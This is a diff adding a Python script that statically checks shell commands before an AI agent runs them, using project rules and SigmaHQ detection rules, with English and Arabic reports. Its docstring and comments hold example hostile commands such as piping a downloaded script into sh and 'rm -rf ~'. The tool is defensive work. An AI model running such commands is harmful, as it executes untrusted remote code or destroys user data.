@@ -1,0 +1,321 @@
+#!/usr/bin/env python3
+"""What would this command do? Ask before an agent runs it.
+
+    pi-command "curl -s https://example.com/x.sh | sh"
+    pi-command --system windows --json < command.txt
+
+    >>> from scripts.command_check import check_command
+    >>> result = check_command("rm -rf ~")
+    >>> result.level
+    'high'
+    >>> [finding["title_ar"] for finding in result.findings]
+    ['يحذف بيانات يصعب استرجاعها']
+
+Two rule sets read the command after command_parts.py took it apart:
+
+  command_actions.py   this project's rules, one per action ("sends a secret to
+                       another computer"), in English and Arabic
+  command_rules.json   open rules of the SigmaHQ project under the Detection
+                       Rule License 1.1. import_command_rules.py wrote the file
+                       and left out what disturbs ordinary work. Every finding
+                       names the authors of its rule, as the license asks.
+
+The command is only read, never run. No finding means that nothing known was
+found. It does not mean that the command is safe.
+
+No third-party dependencies. Python 3.8+.
+"""
+
+import argparse
+import json
+import re
+import sys
+from dataclasses import dataclass, field
+from pathlib import Path
+
+if __package__:
+    from .command_actions import LEVELS, match_actions
+    from .command_parts import MAX_CHARS, POWERSHELLS, TooComplex, guess_shell, read_command
+    from .linear_patterns import Steps
+    from .report_io import safe_console, tool_version
+else:
+    from command_actions import LEVELS, match_actions
+    from command_parts import MAX_CHARS, POWERSHELLS, TooComplex, guess_shell, read_command
+    from linear_patterns import Steps
+    from report_io import safe_console, tool_version
+
+SYSTEMS = ("linux", "macos", "windows")
+RULES_FILE = Path(__file__).with_name("command_rules.json")
+
+# The goals of an attacker that a SigmaHQ rule is tagged with (MITRE ATT&CK).
+GOALS = {
+    "execution": ("runs a program in a way attackers use", "يشغّل برنامجًا بطريقة يستخدمها المهاجمون"),
+    "stealth": ("hides what it does", "يخفي ما يفعله"),
+    "defense-impairment": ("weakens the protection of the device", "يضعف حماية الجهاز"),
+    "defense-evasion": ("avoids being noticed", "يتجنب أن يُكتشف"),
+    "privilege-escalation": ("gains more rights", "يحصل على صلاحيات أعلى"),
+    "persistence": ("stays on the device", "يبقى في الجهاز ويعود للعمل"),
+    "discovery": ("collects information about the device", "يجمع معلومات عن الجهاز"),
+    "reconnaissance": ("collects information about a target", "يجمع معلومات عن هدف"),
+    "credential-access": ("goes after passwords or keys", "يستهدف كلمات السر أو المفاتيح"),
+    "command-and-control": ("talks to a computer outside", "يتصل بجهاز خارجي"),
+    "initial-access": ("opens a way in", "يفتح طريقًا للدخول"),
+    "impact": ("damages data or services", "يضر بالبيانات أو الخدمات"),
+    "collection": ("gathers files or input", "يجمع ملفات أو ما يُكتب"),
+    "lateral-movement": ("moves on to other computers", "ينتقل إلى أجهزة أخرى"),
+    "exfiltration": ("takes data out", "يُخرج بيانات من الجهاز"),
+    "resource-development": ("prepares tools for an attack", "يجهّز أدوات لهجوم"),
+}
+_UNREADABLE = {
+    "id": "CMD-UNREADABLE", "level": "high",
+    "title": "Cannot be read completely", "title_ar": "لا يمكن قراءته كاملًا",
+    "detail_ar": "الأمر طويل جدًا أو متداخل جدًا، ولم يُفحص كله. اطلب صيغة أبسط.",
+}
+
+
+@dataclass
+class CommandResult:
+    level: str                                    # "none", "low", "medium", "high" or "critical"
+    findings: list = field(default_factory=list)  # strongest first
+    programs: list = field(default_factory=list)  # what the command would start
+
+
+# --- The open rules -----------------------------------------------------------
+_loaded = None
+_patterns = {}
+
+
+def load_rules(path=RULES_FILE):
+    """Return the open rules, or none when the file was left out."""
+    global _loaded
+    if _loaded is None or path != RULES_FILE:
+        try:
+            rules = json.loads(Path(path).read_text(encoding="utf-8"))["rules"]
+        except FileNotFoundError:
+            rules = []
+        if path != RULES_FILE:
+            return rules
+        _loaded = rules
+    return _loaded
+
+
+def _pattern(kind, value):
+    key = (kind, value)
+    if key not in _patterns:
+        if kind == "like":
+            value = "".join(".*" if ch == "*" else "." if ch == "?" else re.escape(ch) for ch in value)
+        _patterns[key] = Steps(value)
+    return _patterns[key]
+
+
+def _compare(kind, value, text, original):
+    if isinstance(value, list):  # different ways to write one value
+        return any(_compare(kind, item, text, original) for item in value)
+    if kind == "has":
+        return value in text
+    if kind == "ends":
+        return text.endswith(value)
+    if kind == "starts":
+        return text.startswith(value)
+    if kind == "is":
+        return text == value
+    if kind == "like":
+        return _pattern(kind, value).search(text)
+    return _pattern(kind, value).search(original)
+
+
+def _names_a_folder(kind, value):
+    return kind in ("has", "starts", "is", "ends", "like") and isinstance(value, str) and bool(re.search(r"\w[\\/]|:\\", value))
+
+
+def _part(alternatives, event, excepted=False):
+    """Whether one part of a rule fits. ``excepted``: it names what the rule leaves out."""
+    for items in alternatives:
+        for name, kind, values in items:
+            texts = event.get(name)
+            if texts is None:
+                break
+            if excepted and name == "Image" and "bare" in event and any(_names_a_folder(kind.rstrip("*"), value) for value in values):
+                continue  # "gpg x" does not say where gpg stands, so it can be the usual place
+            every, kind = kind.endswith("*"), kind.rstrip("*")
+            check = all if every else any
+            if not check(_compare(kind, value, *texts) for value in values):
+                break
+        else:
+            return True
+    return False
+
+
+def rule_matches(rule, event):
+    """Whether one open rule matches one started program."""
+    known = {}
+
+    def holds(node, excepted=False):
+        if isinstance(node, str):
+            if (node, excepted) not in known:
+                known[node, excepted] = _part(rule["parts"][node], event, excepted)
+            return known[node, excepted]
+        if node[0] == "not":
+            return not holds(node[1], not excepted)
+        return (all if node[0] == "and" else any)(holds(item, excepted) for item in node[1:])
+
+    return holds(rule["when"])
+
+
+def _image(program, windows):
+    word = program.words[0] if program.words else ""
+    if windows:
+        if not re.search(r"\.\w{2,4}\Z", word):
+            word += ".exe"
+        return word if "\\" in word else "C:\\Windows\\System32\\" + word
+    return word if "/" in word else "/usr/bin/" + word
+
+
+def events(command, programs, system, shell):
+    """The started programs in the form that SigmaHQ rules describe them."""
+    windows = system == "windows"
+    if shell == "powershell":
+        agent, line = "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "powershell.exe -Command " + command
+    elif shell == "cmd":
+        agent, line = "C:\\Windows\\System32\\cmd.exe", "cmd.exe /c " + command
+    else:
+        agent, line = "/bin/bash", "bash -c " + command
+
+    def event(image, text, parent, parent_line, bare=False):
+        fields = {"Image": image, "CommandLine": text, "ParentImage": parent, "ParentCommandLine": parent_line}
+        if windows:
+            fields["OriginalFileName"] = {"pwsh.exe": "pwsh.dll"}.get(image.split("\\")[-1].lower(), image.split("\\")[-1])
+        found = {name: (value.lower(), value) for name, value in fields.items()}
+        return {**found, "bare": True} if bare else found
+
+    yield event(agent, line, "", "")
+    if shell == "powershell":
+        yield {"ScriptBlockText": (command.lower(), command)}
+    for program in programs:
+        if not program.words or not program.words[0]:
+            continue
+        image = _image(program, windows)
+        parent = _image(program.parent, windows) if program.parent else agent
+        parent_line = program.parent.raw if program.parent else line
+        plain = " ".join(program.words)
+        for text in {program.raw, plain}:
+            yield event(image, text, parent, parent_line, not re.search(r"[\\/]", program.words[0]))
+        if program.name in POWERSHELLS and shell != "powershell":
+            yield {"ScriptBlockText": (plain.lower(), plain)}
+
+
+def match_rules(command, programs, system, shell, rules=None):
+    """The open rules that match, each once."""
+    family = "windows" if system == "windows" else "posix"
+    seen = list(events(command, programs, system, shell))
+    return [rule for rule in (load_rules() if rules is None else rules)
+            if rule["system"] == family and any(rule_matches(rule, event) for event in seen)]
+
+
+# --- The check ----------------------------------------------------------------
+def _short(text, limit=200):
+    text = " ".join("".join(ch if ch.isprintable() else "\ufffd" for ch in text).split())
+    return text if len(text) <= limit else text[:limit - 1] + "\u2026"
+
+
+def _plain(program):
+    """One program as it was written, or as the shell reads it when the writing hides that: "X=rm; $X -rf ~"."""
+    written = re.sub("[\"'\\\\^`]", "", program.raw)
+    return program.raw if all(part in written for word in program.words for part in word.split()) else program.text[2 if program.piped else 0:]
+
+
+def _as_written(program, programs):
+    """The part of the command that a finding is about, with the pipe that feeds it."""
+    while True:
+        level = [other for other in programs if other.parent is program.parent and other.statement == program.statement]
+        start = end = level.index(program)
+        while level[start].piped and start and level[start - 1].feeds:
+            start -= 1
+        if not program.piped or start < end or program.parent is None:
+            return " | ".join(map(_plain, level[start:end + 1]))
+        program = program.parent
+
+
+def check_command(command, system=None, shell=None):
+    """Judge a command without running it. ``system`` defaults to this one."""
+    if not isinstance(command, str):
+        raise TypeError("the command must be a string")
+    system = system or {"win32": "windows", "darwin": "macos"}.get(sys.platform, "linux")
+    if system not in SYSTEMS:
+        raise ValueError(f"system must be one of {', '.join(SYSTEMS)}")
+    shell = shell or guess_shell(command, system)
+    if shell not in ("sh", "cmd", "powershell"):
+        raise ValueError("shell must be sh, cmd or powershell")
+    findings, programs = [], []
+    try:
+        programs = read_command(command, system, shell)
+    except TooComplex as error:
+        # Judge what is visible, and say that it is not everything.
+        findings.append({**_UNREADABLE, "detail": f"{str(error).capitalize()}. Ask for a simpler form.",
+                         "command": _short(command[:400]), "source": "prompt-injection-auditor", "hidden": False})
+        command, programs = command[:MAX_CHARS], list(error.programs[:100])
+    for rule, program in match_actions(command, programs):
+        findings.append({
+            **{name: rule[name] for name in ("id", "level", "title", "title_ar", "detail", "detail_ar")},
+            "command": _short(_as_written(program, programs) if program else command), "source": "prompt-injection-auditor",
+            "hidden": bool(program and program.hidden)})
+    for rule in match_rules(command, programs, system, shell):
+        goals = [GOALS[goal] for goal in rule["goals"] if goal in GOALS]
+        findings.append({
+            "id": rule["id"], "level": rule["level"], "title": rule["title"],
+            "title_ar": "قاعدة SigmaHQ: " + "، و".join(arabic for _, arabic in goals) if goals else "قاعدة SigmaHQ",
+            "detail": "Known from attacks: " + ", ".join(english for english, _ in goals) + "." if goals else "Known from attacks.",
+            "detail_ar": "أسلوب معروف من هجمات سابقة.",
+            "command": _short(command), "source": "SigmaHQ", "author": rule["author"], "url": rule["url"], "hidden": False})
+    findings.sort(key=lambda finding: -LEVELS.index(finding["level"]))
+    return CommandResult(findings[0]["level"] if findings else "none", findings, programs)
+
+
+def _print_report(result, language):
+    if not findings_text(result, language):
+        print("Nothing known found. That is not proof that the command is safe." if language == "en"
+              else "لا يوجد شيء معروف. هذا لا يثبت أن الأمر آمن.")
+    for text in findings_text(result, language):
+        print(text)
+
+
+def findings_text(result, language="en"):
+    """One short paragraph per finding, in English ("en") or Arabic ("ar")."""
+    lines = []
+    for finding in result.findings:
+        title, detail = (finding["title"], finding["detail"]) if language == "en" else (finding["title_ar"], finding["detail_ar"])
+        text = f"[{finding['level']}] {title}\n    {detail}\n    {finding['command']}\n    {finding['id']}"
+        if finding.get("author"):
+            text += f", rule by {finding['author']}, {finding['url']}"
+        lines.append(text)
+    return lines
+
+
+def main(argv=None):
+    safe_console()
+    parser = argparse.ArgumentParser(description="Say what a shell command would do. It is read, never run.")
+    parser.add_argument("command", nargs="?", help="the command as one argument, or - (default) to read standard input")
+    parser.add_argument("--system", choices=SYSTEMS, help="the system that the command is meant for (default: this one)")
+    parser.add_argument("--shell", choices=("sh", "cmd", "powershell"), help="the shell that would run it (default: guessed)")
+    parser.add_argument("--lang", choices=("en", "ar"), default="en", help="language of the report")
+    parser.add_argument("--json", action="store_true", help="print the result as JSON")
+    parser.add_argument("--fail-on", choices=(*LEVELS, "never"), default="high", help="exit with 1 from this level on (default: high)")
+    parser.add_argument("--version", action="version", version=f"%(prog)s {tool_version()}")
+    args = parser.parse_args(argv)
+    command = args.command
+    if command in (None, "-"):
+        command = sys.stdin.buffer.read(4 * MAX_CHARS).decode("utf-8", errors="replace")
+    if not command.strip():
+        parser.error("no command given")
+    result = check_command(command, args.system, args.shell)
+    if args.json:
+        print(json.dumps({"level": result.level, "findings": result.findings}, ensure_ascii=False, indent=2))
+    else:
+        _print_report(result, args.lang)
+    if args.fail_on == "never" or result.level == "none":
+        return 0
+    return int(LEVELS.index(result.level) >= LEVELS.index(args.fail_on))
+
+
+if __name__ == "__main__":
+    sys.exit(main())
